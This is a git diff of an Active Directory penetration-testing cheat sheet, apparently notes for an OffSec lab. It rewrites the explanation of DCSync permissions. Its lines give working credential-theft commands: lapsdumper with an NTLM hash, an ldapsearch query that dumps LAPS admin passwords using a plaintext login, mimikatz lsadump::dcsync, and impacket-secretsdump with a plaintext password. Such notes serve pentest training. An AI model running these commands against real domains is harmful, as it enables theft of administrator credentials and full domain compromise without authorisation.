@@ -90,9 +90,11 @@ lapsdumper -u user -p e52cac67419a9a224a3b108f3fa6cb6d:8846f7eaee8fb117ad06bdd83
 ldapsearch -v -c -D fmcsorley@hutch.offsec -w CrabSharkJellyfish192 -b "DC=hutch,DC=offsec" -H ldap://192.168.153.122 "(ms-MCS-AdmPwd=*)" ms-MCS-AdmPwd
 ```
 ### Domain Controller Synchronization
->The DCSync permission implies having these permissions over the domain itself: DS-Replication-Get-Changes, Replicating Directory Changes All and Replicating Directory Changes In Filtered Set.
-
->To perform this attack, we need a user that is a member of Domain Admins, Enterprise Admins, or Administrators, because there are certain rights required to start the replication. Alternatively, we can leverage a user with these rights assigned, though we're far less likely to encounter one of these in a real penetration test.
+Required:   
+Replicating Directory Changes    
+Replicating Directory Changes All  
+By default, Domain admins, enterprise admins, administrators, DC Computer Accounts have above permissions.  
+Furthermore, if there is ACL assigned above permissions to low-privileged user, dcsync can still be performed.
 ```
 lsadump::dcsync /domain:domain /user:<user>
 kali: impacket-secretsdump -just-dc corp.com/controlledUser:"BrouhahaTungPerorateBroom2023\!"@192.168.50.70
